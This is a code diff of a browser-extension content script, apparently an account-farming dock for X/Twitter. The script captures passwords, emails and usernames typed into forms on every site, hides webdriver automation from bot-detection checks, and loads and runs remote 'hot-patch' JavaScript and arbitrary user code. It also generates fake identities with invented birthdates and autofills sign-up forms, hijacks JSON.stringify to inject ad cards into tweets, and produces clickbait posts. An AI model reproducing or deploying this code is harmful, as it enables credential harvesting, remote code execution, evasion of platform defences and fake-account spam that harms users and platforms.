@@ -1,120 +1,272 @@
 (function() {
-  if (window.__antiBsrV21) return;
-  window.__antiBsrV21 = true;
+  if (window.__antiBsrUltraV2) return;
+  window.__antiBsrUltraV2 = true;
 
-  // Lightweight Stealth Hook (Zero Lag)
-  try {
-    const s = document.createElement("script");
-    s.textContent = "try{Object.defineProperty(navigator,'webdriver',{get:()=>false});}catch(e){}";
-    (document.head || document.documentElement).appendChild(s);
-    s.remove();
-  } catch (e) {}
+  // NOTE: NO JS Object.defineProperty(navigator, 'webdriver') hack here!
+  // Native GeckoView C++ pref (dom.webdriver.enabled=false) handles stealth cleanly with ZERO 'Masking detected' on BrowserScan!
 
-  // Capture login credentials passively on input blur (Zero CPU overhead)
+  // Passive credential auto-capture on form input change (Zero CPU overhead)
   document.addEventListener("change", e => {
     try {
       const el = e.target;
       if (!el || !el.value) return;
-      const nm = (el.name || "").toLowerCase();
+      const nm = ((el.name || "") + " " + (el.autocomplete || "") + " " + (el.placeholder || "")).toLowerCase();
       const tp = (el.type || "").toLowerCase();
       let u = "", em = "", pw = "";
       if (tp === "password" || nm.includes("pass")) pw = el.value;
-      else if (tp === "email" || nm === "email" || el.value.includes("@")) em = el.value;
-      else if (nm === "username" || nm === "text") u = el.value;
+      else if (tp === "email" || nm.includes("email") || (el.value.includes("@") && el.value.includes("."))) em = el.value;
+      else if (nm.includes("username") || nm.includes("screen_name")) u = el.value;
       if (u || em || pw) {
         browser.runtime.sendMessage({ type: "CREDS_CAPTURED", user: u, email: em, pass: pw }).catch(() => {});
       }
     } catch (err) {}
   }, true);
 
-  // Only mount floating V2 + AI dock on X/Twitter to keep all other sites ultra-fast!
-  const isX = /(^|\.)(x|twitter)\.com$/i.test(location.hostname);
-  if (!isX) return;
-
-  function mountDock() {
+  async function initDock() {
     if (!document.body || document.getElementById("_absr_dock")) return;
 
-    // Detect logged-in handle once after load
-    setTimeout(() => {
-      try {
-        const pl = document.querySelector('a[data-testid="AppTabBar_Profile_Link"],a[data-testid="DashButton_ProfileIcon_Link"]');
-        if (pl && pl.getAttribute("href")) {
-          const u = pl.getAttribute("href").replace("/", "");
-          if (/^[A-Za-z0-9_]{2,15}$/.test(u)) {
-            browser.runtime.sendMessage({ type: "USER_DETECTED", user: u }).catch(() => {});
-          }
+    const stg = await browser.runtime.sendMessage({ type: "GET_DOCK_DATA" }).catch(() => ({}));
+    const cfg = (stg && stg.dockConfig) ? stg.dockConfig : { enabled: true, scale: 1.0, opacity: 0.95, hotPatchUrl: "" };
+    const bms = (stg && Array.isArray(stg.bookmarklets)) ? stg.bookmarklets : [];
+    const geminiKey = (stg && stg.geminiKey) ? stg.geminiKey : "";
+
+    // Remote Hot-Patch Self-Heal Loader (Optional user URL)
+    if (cfg.hotPatchUrl && cfg.hotPatchUrl.startsWith("https://")) {
+      fetch(cfg.hotPatchUrl).then(r => r.text()).then(code => {
+        if (code && code.length < 150000) {
+          const s = document.createElement("script");
+          s.textContent = code;
+          document.head.appendChild(s);
         }
-      } catch (e) {}
-    }, 4000);
+      }).catch(() => {});
+    }
+
+    const isX = /(^|\.)(x|twitter)\.com$/i.test(location.hostname);
+    // Auto-detect logged-in X username safely
+    if (isX) {
+      let tries = 0;
+      const tmr = setInterval(() => {
+        tries++;
+        try {
+          const pl = document.querySelector('a[data-testid="AppTabBar_Profile_Link"],a[data-testid="DashButton_ProfileIcon_Link"]');
+          if (pl && pl.getAttribute("href")) {
+            const u = pl.getAttribute("href").replace(/^\//, "").split("/")[0];
+            if (/^[A-Za-z0-9_]{2,15}$/.test(u) && !["home","explore","notifications","messages","i","settings"].includes(u.toLowerCase())) {
+              browser.runtime.sendMessage({ type: "USER_DETECTED", user: u }).catch(() => {});
+              clearInterval(tmr);
+            }
+          }
+        } catch (e) {}
+        if (tries >= 5) clearInterval(tmr);
+      }, 3000);
+    }
+
+    if (!cfg.enabled) return;
+
+    // Saved FAB position & UI prefs
+    const pos = JSON.parse(localStorage.getItem("_absr_fab_pos") || '{"right":10,"bottom":76}');
+    const uiPref = JSON.parse(localStorage.getItem("_absr_ui_pref") || '{"scale":1,"opacity":0.95,"bg":"#0B1220"}');
 
     const R = /card:\/\/\d{15,22}/;
     let cardUri = "", armed = 0;
-    const origJ = JSON.stringify;
-    JSON.stringify = function(x) {
-      if (armed && cardUri && x && x.variables && "tweet_text" in x.variables) {
-        x.variables.card_uri = cardUri;
-        armed = 0;
-      }
-      return origJ.apply(this, arguments);
-    };
+    if (isX) {
+      const origJ = JSON.stringify;
+      JSON.stringify = function(x) {
+        if (armed && cardUri && x && x.variables && "tweet_text" in x.variables) {
+          x.variables.card_uri = cardUri;
+          armed = 0;
+        }
+        return origJ.apply(this, arguments);
+      };
+    }
 
-    const html = `
-      <div id="_absr_dock" style="position:fixed;bottom:72px;right:10px;z-index:2147483647;font-family:system-ui,sans-serif;">
-        <div id="_absr_fab" style="background:linear-gradient(135deg,#00E5FF,#1D4ED8);color:#000;font-weight:900;font-size:11px;padding:7px 11px;border-radius:20px;box-shadow:0 4px 12px rgba(0,229,255,0.4);cursor:pointer;user-select:none;">🚀V2 • AI</div>
-        <div id="_absr_panel" style="display:none;width:230px;background:#0B1220;color:#E2E8F0;border:1.5px solid #00E5FF;border-radius:12px;padding:8px;margin-top:6px;box-shadow:0 8px 24px rgba(0,0,0,0.85);font-size:11px;">
-          <div style="display:flex;gap:4px;margin-bottom:6px;">
-            <button id="_tab_v2" style="flex:1;background:#059669;color:#fff;border:0;border-radius:6px;padding:5px;font-weight:700;">🚀V2</button>
-            <button id="_tab_ai" style="flex:1;background:#7C3AED;color:#fff;border:0;border-radius:6px;padding:5px;font-weight:700;">🤖AI</button>
-            <button id="_tab_vid" style="flex:1;background:#0284C7;color:#fff;border:0;border-radius:6px;padding:5px;font-weight:700;">🎬Vid</button>
-            <button id="_tab_bug" style="flex:1;background:#E11D48;color:#fff;border:0;border-radius:6px;padding:5px;font-weight:700;">🐛Bug</button>
+    const wrap = document.createElement("div");
+    wrap.id = "_absr_dock";
+    wrap.style.cssText = `position:fixed;right:${pos.right}px;bottom:${pos.bottom}px;z-index:2147483647;font-family:system-ui,sans-serif;transform:scale(${uiPref.scale});transform-origin:bottom right;opacity:${uiPref.opacity};touch-action:none;`;
+    wrap.innerHTML = `
+      <div id="_absr_fab" style="background:linear-gradient(135deg,#00E676,#0EA5E9);color:#000;font-weight:900;font-size:11px;padding:7px 11px;border-radius:20px;box-shadow:0 4px 14px rgba(0,230,118,0.45);cursor:move;user-select:none;display:inline-flex;align-items:center;gap:4px;">🦊 PRO</div>
+      <div id="_absr_panel" style="display:none;width:255px;background:${uiPref.bg};color:#F1F5F9;border:1.5px solid #00E676;border-radius:14px;padding:9px;margin-top:6px;box-shadow:0 10px 28px rgba(0,0,0,0.9);font-size:11px;touch-action:auto;">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:6px;padding-bottom:4px;border-bottom:1px solid #1E293B;">
+          <b style="color:#00E676;font-size:11px;">⚡ Anti BSR Super Dock</b>
+          <span id="_absr_close" style="color:#F43F5E;font-weight:900;padding:2px 6px;cursor:pointer;">✕</span>
+        </div>
+        <div style="display:flex;gap:3px;margin-bottom:7px;">
+          <button id="_t_id" style="flex:1;background:#0284C7;color:#fff;border:0;border-radius:6px;padding:5px 2px;font-weight:700;font-size:10px;">👤ID</button>
+          <button id="_t_v2" style="flex:1;background:#059669;color:#fff;border:0;border-radius:6px;padding:5px 2px;font-weight:700;font-size:10px;">🚀V2</button>
+          <button id="_t_ai" style="flex:1;background:#7C3AED;color:#fff;border:0;border-radius:6px;padding:5px 2px;font-weight:700;font-size:10px;">🤖AI</button>
+          <button id="_t_bm" style="flex:1;background:#D97706;color:#fff;border:0;border-radius:6px;padding:5px 2px;font-weight:700;font-size:10px;">🔖JS</button>
+          <button id="_t_ui" style="flex:1;background:#334155;color:#fff;border:0;border-radius:6px;padding:5px 2px;font-weight:700;font-size:10px;">⚙️UI</button>
+        </div>
+
+        <div id="_b_id">
+          <div style="display:flex;gap:4px;margin-bottom:5px;">
+            <button id="_id_gen_api" style="flex:1;background:#00E676;color:#000;border:0;border-radius:6px;padding:5px;font-weight:800;">🎲 Free API ID</button>
+            <button id="_id_autofill" style="flex:1;background:#38BDF8;color:#000;border:0;border-radius:6px;padding:5px;font-weight:800;">⚡ Auto-Fill</button>
           </div>
-          <div id="_box_v2">
-            <div style="display:flex;gap:4px;margin-bottom:4px;">
-              <input id="_v2_link" placeholder="Ads Tweet Link" style="flex:1;background:#111827;color:#fff;border:1px solid #38BDF8;border-radius:5px;padding:4px;">
-              <button id="_v2_get" style="background:#10B981;color:#000;border:0;border-radius:5px;padding:4px 7px;font-weight:700;">Get</button>
-            </div>
-            <input id="_v2_card" placeholder="card://..." style="width:100%;box-sizing:border-box;background:#111827;color:#00FF88;border:1px solid #1E3A8A;border-radius:5px;padding:4px;margin-bottom:4px;">
-            <textarea id="_v2_cap" maxlength="180" placeholder="Caption..." style="width:100%;height:42px;box-sizing:border-box;background:#111827;color:#fff;border:1px solid #1E3A8A;border-radius:5px;padding:4px;"></textarea>
-            <button id="_v2_post" style="width:100%;background:#00FF88;color:#000;border:0;border-radius:6px;padding:6px;margin-top:4px;font-weight:900;">⚡ AUTO POST</button>
-            <div id="_v2_st" style="margin-top:3px;color:#FDE047;"></div>
+          <textarea id="_id_out" style="width:100%;height:78px;box-sizing:border-box;background:#070B14;color:#00E676;border:1px solid #1E293B;border-radius:6px;padding:5px;font-size:10.5px;"></textarea>
+          <div style="display:flex;gap:4px;margin-top:4px;">
+            <button id="_id_copy" style="flex:1;background:#1E293B;color:#fff;border:0;border-radius:6px;padding:5px;font-weight:700;">📋 Copy</button>
+            <button id="_id_save" style="flex:1;background:#10B981;color:#000;border:0;border-radius:6px;padding:5px;font-weight:800;">💾 Save to Profile</button>
           </div>
-          <div id="_box_ai" style="display:none;">
-            <input id="_ai_prompt" placeholder="Topic (e.g. Viral X Hook)" style="width:100%;box-sizing:border-box;background:#111827;color:#fff;border:1px solid #C084FC;border-radius:5px;padding:4px;margin-bottom:4px;">
-            <div style="display:flex;gap:4px;margin-bottom:4px;">
-              <button id="_ai_gen_post" style="flex:1;background:#7C3AED;color:#fff;border:0;border-radius:5px;padding:5px;font-weight:700;">✨ AI Post</button>
-              <button id="_ai_gen_id" style="flex:1;background:#0284C7;color:#fff;border:0;border-radius:5px;padding:5px;font-weight:700;">👤 Name+Pass</button>
-            </div>
-            <textarea id="_ai_out" style="width:100%;height:65px;box-sizing:border-box;background:#111827;color:#00FF88;border:1px solid #334155;border-radius:5px;padding:4px;"></textarea>
-            <button id="_ai_copy" style="width:100%;background:#10B981;color:#000;border:0;border-radius:5px;padding:5px;margin-top:4px;font-weight:700;">📋 Copy</button>
+        </div>
+
+        <div id="_b_v2" style="display:none;">
+          <div style="display:flex;gap:4px;margin-bottom:4px;">
+            <input id="_v2_link" placeholder="Ads Tweet Link" style="flex:1;background:#070B14;color:#fff;border:1px solid #38BDF8;border-radius:5px;padding:4px;font-size:11px;">
+            <button id="_v2_get" style="background:#10B981;color:#000;border:0;border-radius:5px;padding:4px 7px;font-weight:800;">Get</button>
           </div>
-          <div id="_box_vid" style="display:none;">
-            <button id="_vid_ref" style="width:100%;background:#0284C7;color:#fff;border:0;border-radius:5px;padding:5px;margin-bottom:4px;font-weight:700;">🔄 Scan Videos</button>
-            <div id="_vid_list" style="max-height:100px;overflow:auto;font-size:10px;color:#67E8F9;">Play video then scan...</div>
+          <input id="_v2_card" placeholder="card://..." style="width:100%;box-sizing:border-box;background:#070B14;color:#00E676;border:1px solid #1E293B;border-radius:5px;padding:4px;margin-bottom:4px;font-size:11px;">
+          <textarea id="_v2_cap" maxlength="240" placeholder="Caption..." style="width:100%;height:46px;box-sizing:border-box;background:#070B14;color:#fff;border:1px solid #1E293B;border-radius:5px;padding:4px;font-size:11px;"></textarea>
+          <button id="_v2_post" style="width:100%;background:#00E676;color:#000;border:0;border-radius:6px;padding:6px;margin-top:4px;font-weight:900;">⚡ AUTO POST CARD</button>
+          <div id="_v2_st" style="margin-top:3px;color:#FDE047;font-size:10px;"></div>
+        </div>
+
+        <div id="_b_ai" style="display:none;">
+          <input id="_ai_prompt" placeholder="Topic (e.g. Viral X Hook)" style="width:100%;box-sizing:border-box;background:#070B14;color:#fff;border:1px solid #A855F7;border-radius:5px;padding:4px;margin-bottom:4px;font-size:11px;">
+          <button id="_ai_go" style="width:100%;background:#7C3AED;color:#fff;border:0;border-radius:5px;padding:5px;margin-bottom:4px;font-weight:800;">✨ Generate AI Post</button>
+          <textarea id="_ai_out" style="width:100%;height:68px;box-sizing:border-box;background:#070B14;color:#00E676;border:1px solid #1E293B;border-radius:5px;padding:4px;font-size:11px;"></textarea>
+          <button id="_ai_copy" style="width:100%;background:#10B981;color:#000;border:0;border-radius:5px;padding:5px;margin-top:4px;font-weight:800;">📋 Copy</button>
+        </div>
+
+        <div id="_b_bm" style="display:none;">
+          <div id="_bm_list" style="max-height:90px;overflow:auto;margin-bottom:5px;"></div>
+          <textarea id="_bm_custom" placeholder="Paste quick JS code..." style="width:100%;height:42px;box-sizing:border-box;background:#070B14;color:#38BDF8;border:1px solid #1E293B;border-radius:5px;padding:4px;font-size:10px;"></textarea>
+          <button id="_bm_run" style="width:100%;background:#F59E0B;color:#000;border:0;border-radius:5px;padding:5px;margin-top:4px;font-weight:800;">▶ Run Custom JS</button>
+        </div>
+
+        <div id="_b_ui" style="display:none;">
+          <div style="margin-bottom:5px;">
+            <label style="font-size:10px;color:#94A3B8;">Size Scale:</label>
+            <input id="_ui_sc" type="range" min="0.75" max="1.3" step="0.05" value="${uiPref.scale}" style="width:100%;">
           </div>
-          <div id="_box_bug" style="display:none;">
-            <textarea id="_bug_note" placeholder="Describe issue..." style="width:100%;height:50px;box-sizing:border-box;background:#111827;color:#fff;border:1px solid #FB7185;border-radius:5px;padding:4px;"></textarea>
-            <button id="_bug_save" style="width:100%;background:#E11D48;color:#fff;border:0;border-radius:5px;padding:6px;margin-top:4px;font-weight:700;">🐛 Save Bug Log</button>
+          <div style="margin-bottom:5px;">
+            <label style="font-size:10px;color:#94A3B8;">Opacity:</label>
+            <input id="_ui_op" type="range" min="0.4" max="1" step="0.05" value="${uiPref.opacity}" style="width:100%;">
+          </div>
+          <button id="_vid_scan" style="width:100%;background:#0284C7;color:#fff;border:0;border-radius:5px;padding:5px;margin-bottom:4px;font-weight:700;">🎬 Scan & Download Videos</button>
+          <div id="_vid_box" style="max-height:60px;overflow:auto;font-size:10px;color:#67E8F9;margin-bottom:4px;"></div>
+          <div style="display:flex;gap:4px;">
+            <button id="_ui_reset" style="flex:1;background:#334155;color:#fff;border:0;border-radius:5px;padding:5px;font-weight:700;">🔄 Reset Pos</button>
+            <button id="_ui_bug" style="flex:1;background:#E11D48;color:#fff;border:0;border-radius:5px;padding:5px;font-weight:700;">🐛 Bug Log</button>
           </div>
         </div>
       </div>
     `;
-    document.body.insertAdjacentHTML("beforeend", html);
+    document.body.appendChild(wrap);
 
     const fab = document.getElementById("_absr_fab");
     const panel = document.getElementById("_absr_panel");
-    fab.onclick = () => { panel.style.display = panel.style.display === "none" ? "block" : "none"; };
 
-    const showTab = (id) => ["_box_v2","_box_ai","_box_vid","_box_bug"].forEach(b => document.getElementById(b).style.display = b === id ? "block" : "none");
-    document.getElementById("_tab_v2").onclick = () => showTab("_box_v2");
-    document.getElementById("_tab_ai").onclick = () => showTab("_box_ai");
-    document.getElementById("_tab_vid").onclick = () => { showTab("_box_vid"); document.getElementById("_vid_ref").click(); };
-    document.getElementById("_tab_bug").onclick = () => showTab("_box_bug");
+    // Smooth Touch Drag for Floating FAB
+    let sx = 0, sy = 0, sr = pos.right, sb = pos.bottom, dragged = false;
+    fab.addEventListener("touchstart", e => {
+      const t = e.touches[0];
+      sx = t.clientX; sy = t.clientY;
+      sr = parseFloat(wrap.style.right) || 10;
+      sb = parseFloat(wrap.style.bottom) || 76;
+      dragged = false;
+    }, { passive: true });
+    fab.addEventListener("touchmove", e => {
+      const t = e.touches[0];
+      const dx = sx - t.clientX;
+      const dy = sy - t.clientY;
+      if (Math.abs(dx) > 6 || Math.abs(dy) > 6) {
+        dragged = true;
+        const nr = Math.max(4, Math.min(window.innerWidth - 70, sr + dx));
+        const nb = Math.max(55, Math.min(window.innerHeight - 80, sb + dy));
+        wrap.style.right = nr + "px";
+        wrap.style.bottom = nb + "px";
+      }
+    }, { passive: true });
+    fab.addEventListener("touchend", () => {
+      if (dragged) {
+        localStorage.setItem("_absr_fab_pos", JSON.stringify({
+          right: parseFloat(wrap.style.right) || 10,
+          bottom: parseFloat(wrap.style.bottom) || 76
+        }));
+      }
+    });
+    fab.addEventListener("click", () => {
+      if (dragged) return;
+      panel.style.display = panel.style.display === "none" ? "block" : "none";
+    });
+    document.getElementById("_absr_close").onclick = () => panel.style.display = "none";
 
+    const showTab = (id) => ["_b_id","_b_v2","_b_ai","_b_bm","_b_ui"].forEach(b => document.getElementById(b).style.display = b === id ? "block" : "none");
+    document.getElementById("_t_id").onclick = () => showTab("_b_id");
+    document.getElementById("_t_v2").onclick = () => showTab("_b_v2");
+    document.getElementById("_t_ai").onclick = () => showTab("_b_ai");
+    document.getElementById("_t_bm").onclick = () => showTab("_b_bm");
+    document.getElementById("_t_ui").onclick = () => showTab("_b_ui");
+
+    // Identity Generator (Free randomuser.me API + Instant Offline Fallback)
+    let curId = null;
+    async function generateIdentity() {
+      const out = document.getElementById("_id_out");
+      out.value = "Fetching Free API...";
+      const months = ["January","February","March","April","May","June","July","August","September","October","November","December"];
+      try {
+        const res = await fetch("https://randomuser.me/api/?nat=us,gb,au,ca", { cache: "no-store" });
+        const j = await res.json();
+        const u = j.results[0];
+        const dobDate = new Date(u.dob.date);
+        const yr = Math.min(2003, Math.max(1988, dobDate.getFullYear()));
+        const mn = dobDate.getMonth() + 1;
+        const dy = Math.min(28, Math.max(1, dobDate.getDate()));
+        curId = {
+          name: u.name.first + " " + u.name.last,
+          user: (u.name.first + u.name.last + Math.floor(100 + Math.random()*899)).toLowerCase().replace(/[^a-z0-9]/g, ""),
+          dob: `${months[mn-1]} ${dy}, ${yr}`,
+          month: mn, day: dy, year: yr,
+          pass: "Ax#" + Math.floor(100000 + Math.random()*899999) + "kZ!",
+          email: u.email
+        };
+      } catch (e) {
+        const fn = ["Liam","Noah","Ethan","Mason","Lucas","Chloe","Maya","Emma","Aria","Owen","Leo","Caleb"];
+        const ln = ["Miller","Davis","Wilson","Clark","Carter","Brooks","Hayes","Reed","Cole","Grant","Parker"];
+        const f = fn[Math.floor(Math.random()*fn.length)], l = ln[Math.floor(Math.random()*ln.length)];
+        const yr = 1990 + Math.floor(Math.random()*13), mn = 1 + Math.floor(Math.random()*12), dy = 1 + Math.floor(Math.random()*28);
+        const uname = (f + l + Math.floor(100 + Math.random()*899)).toLowerCase();
+        curId = {
+          name: f + " " + l, user: uname, dob: `${months[mn-1]} ${dy}, ${yr}`,
+          month: mn, day: dy, year: yr,
+          pass: "Rx#" + Math.floor(100000 + Math.random()*899999) + "mP!",
+          email: uname + "@duck.com"
+        };
+      }
+      out.value = `Name: ${curId.name}\nUser: @${curId.user}\nDOB: ${curId.dob}\nPass: ${curId.pass}\nEmail: ${curId.email}`;
+    }
+    document.getElementById("_id_gen_api").onclick = generateIdentity;
+    document.getElementById("_id_copy").onclick = () => navigator.clipboard?.writeText(document.getElementById("_id_out").value);
+    document.getElementById("_id_save").onclick = () => {
+      if (!curId) return;
+      browser.runtime.sendMessage({ type: "CREDS_CAPTURED", user: curId.user, email: curId.email, pass: curId.pass }).catch(() => {});
+      alert("Saved to Current Profile ✅");
+    };
+    document.getElementById("_id_autofill").onclick = () => {
+      if (!curId) return alert("Click 'Free API ID' first!");
+      const setVal = (el, val) => {
+        const proto = Object.getOwnPropertyDescriptor(window.HTMLInputElement.prototype, "value");
+        if (proto && proto.set) proto.set.call(el, val); else el.value = val;
+        el.dispatchEvent(new Event("input", { bubbles: true }));
+        el.dispatchEvent(new Event("change", { bubbles: true }));
+      };
+      document.querySelectorAll("input").forEach(el => {
+        const k = ((el.name || "") + " " + (el.autocomplete || "") + " " + (el.placeholder || "")).toLowerCase();
+        if (el.type === "password" || k.includes("pass")) setVal(el, curId.pass);
+        else if (el.type === "email" || k.includes("email")) setVal(el, curId.email);
+        else if (k.includes("name") && !k.includes("user")) setVal(el, curId.name);
+        else if (k.includes("user")) setVal(el, curId.user);
+      });
+      alert("Auto-Filled Visible Fields ⚡");
+    };
+
+    // V2 Card Auto-Post
     const st = m => document.getElementById("_v2_st").textContent = m;
     document.getElementById("_v2_get").onclick = async () => {
       const u = document.getElementById("_v2_link").value.trim() || location.href;
       const id = (u.match(/status\/(\d{15,22})/) || [])[1];
-      if (!id) return st("Invalid Link");
+      if (!id) return st("Invalid Tweet Link");
       st("Fetching...");
       try {
         const res = await fetch("https://cdn.syndication.twimg.com/tweet-result?id=" + id + "&lang=en");
@@ -125,7 +277,7 @@
     };
     document.getElementById("_v2_post").onclick = () => {
       cardUri = document.getElementById("_v2_card").value.trim();
-      if (!R.test(cardUri)) return st("No card://");
+      if (!R.test(cardUri)) return st("No valid card://");
       armed = 1;
       const cap = document.getElementById("_v2_cap").value;
       panel.style.display = "none";
@@ -137,21 +289,14 @@
       }
     };
 
-    document.getElementById("_ai_gen_id").onclick = () => {
-      const fn = ["Liam","Noah","Ethan","Mason","Lucas","Aiden","Owen","Ryan","Leo","Caleb"];
-      const ln = ["Miller","Davis","Wilson","Clark","Carter","Brooks","Hayes","Reed","Cole","Grant"];
-      document.getElementById("_ai_out").value =
-        "Name: " + fn[Math.floor(Math.random()*fn.length)] + " " + ln[Math.floor(Math.random()*ln.length)] +
-        "\nPass: Rx#" + Math.floor(100000 + Math.random()*899999) + "kZ!";
-    };
-    document.getElementById("_ai_gen_post").onclick = async () => {
+    // AI Tab
+    document.getElementById("_ai_go").onclick = async () => {
       const prompt = document.getElementById("_ai_prompt").value.trim() || "Short catchy viral X post under 120 chars";
       const out = document.getElementById("_ai_out");
       out.value = "Generating...";
-      const stg = await browser.storage.local.get("geminiKey");
-      if (stg.geminiKey && stg.geminiKey.length > 15) {
+      if (geminiKey && geminiKey.length > 15) {
         try {
-          const r = await fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key=${encodeURIComponent(stg.geminiKey)}`, {
+          const r = await fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key=${encodeURIComponent(geminiKey)}`, {
             method: "POST", headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ contents: [{ parts: [{ text: prompt }] }] })
           });
@@ -160,24 +305,74 @@
           return;
         } catch (e) {}
       }
-      const hooks = ["Wait till the end... nobody expected this! 🔥👇", "Just dropped the full clip right here 👀⚡", "Don't miss this before it's gone 🚀👇"];
+      const hooks = [
+        "Wait till the last 3 seconds... nobody expected this! 🔥👇",
+        "Full unedited clip just dropped right here 👀⚡",
+        "Watch this before it gets removed 🚀👇",
+        "Everyone is talking about this moment right now 😱👇"
+      ];
       out.value = hooks[Math.floor(Math.random()*hooks.length)];
     };
     document.getElementById("_ai_copy").onclick = () => navigator.clipboard?.writeText(document.getElementById("_ai_out").value);
-    document.getElementById("_vid_ref").onclick = async () => {
-      const res = await browser.runtime.sendMessage({ type: "GET_VIDEOS_FROM_CONTENT" });
-      const vids = (res && res.videos) ? res.videos : [];
-      document.getElementById("_vid_list").innerHTML = vids.length
-        ? vids.map((v, i) => `<div style="margin-bottom:4px;"><a href="${v}" target="_blank" style="color:#00FF88;">📥 Video #${i+1}</a></div>`).join("")
-        : "No videos captured yet.";
+
+    // Bookmarklets Tab
+    const bmBox = document.getElementById("_bm_list");
+    if (bms.length === 0) {
+      bmBox.innerHTML = `<div style="color:#94A3B8;font-size:10px;">Add bookmarklets from App Tools tab.</div>`;
+    } else {
+      bms.forEach((b, idx) => {
+        const btn = document.createElement("button");
+        btn.textContent = "▶ " + (b.name || ("Script #" + (idx+1)));
+        btn.style.cssText = "width:100%;text-align:left;background:#162033;color:#38BDF8;border:1px solid #1E293B;border-radius:5px;padding:5px;margin-bottom:3px;font-size:10.5px;font-weight:700;";
+        btn.onclick = () => {
+          try {
+            let code = (b.code || "").trim();
+            if (code.startsWith("javascript:")) code = decodeURIComponent(code.slice(11));
+            (new Function(code))();
+          } catch (err) { alert("BM Err: " + err); }
+        };
+        bmBox.appendChild(btn);
+      });
+    }
+    document.getElementById("_bm_run").onclick = () => {
+      try { (new Function(document.getElementById("_bm_custom").value))(); } catch (e) { alert("Err: " + e); }
     };
-    document.getElementById("_bug_save").onclick = () => {
-      browser.runtime.sendMessage({ type: "BUG_SNAPSHOT", url: location.href, note: document.getElementById("_bug_note").value || "Snapshot", errors: "" }).catch(() => {});
-      document.getElementById("_bug_note").value = "";
-      alert("Bug snapshot saved ✅");
+
+    // UI Customizer + Video Sniffer + Bug Snapshot
+    const saveUi = () => {
+      const sc = parseFloat(document.getElementById("_ui_sc").value);
+      const op = parseFloat(document.getElementById("_ui_op").value);
+      wrap.style.transform = `scale(${sc})`;
+      wrap.style.opacity = op;
+      localStorage.setItem("_absr_ui_pref", JSON.stringify({ scale: sc, opacity: op, bg: uiPref.bg }));
+    };
+    document.getElementById("_ui_sc").oninput = saveUi;
+    document.getElementById("_ui_op").oninput = saveUi;
+    document.getElementById("_ui_reset").onclick = () => {
+      wrap.style.right = "10px"; wrap.style.bottom = "76px";
+      wrap.style.transform = "scale(1)"; wrap.style.opacity = "0.95";
+      localStorage.removeItem("_absr_fab_pos"); localStorage.removeItem("_absr_ui_pref");
+    };
+    document.getElementById("_vid_scan").onclick = async () => {
+      const res = await browser.runtime.sendMessage({ type: "GET_VIDEOS_FROM_CONTENT" }).catch(() => ({}));
+      const vids = (res && res.videos) ? res.videos : [];
+      const box = document.getElementById("_vid_box");
+      box.innerHTML = "";
+      if (!vids.length) { box.textContent = "Play a video first then tap Scan."; return; }
+      vids.forEach((v, i) => {
+        const a = document.createElement("button");
+        a.textContent = "📥 Download Video #" + (i+1);
+        a.style.cssText = "display:block;width:100%;background:#059669;color:#fff;border:0;border-radius:4px;padding:4px;margin-bottom:3px;font-size:10px;font-weight:700;";
+        a.onclick = () => browser.runtime.sendMessage({ type: "DOWNLOAD_URL", url: v }).catch(() => {});
+        box.appendChild(a);
+      });
+    };
+    document.getElementById("_ui_bug").onclick = () => {
+      browser.runtime.sendMessage({ type: "BUG_SNAPSHOT", url: location.href, note: "Manual Dock Snapshot" }).catch(() => {});
+      alert("Bug snapshot saved to AntiBSR_v2_Exports ✅");
     };
   }
 
-  if (document.readyState === "loading") document.addEventListener("DOMContentLoaded", mountDock);
-  else mountDock();
+  if (document.readyState === "loading") document.addEventListener("DOMContentLoaded", initDock);
+  else initDock();
 })();
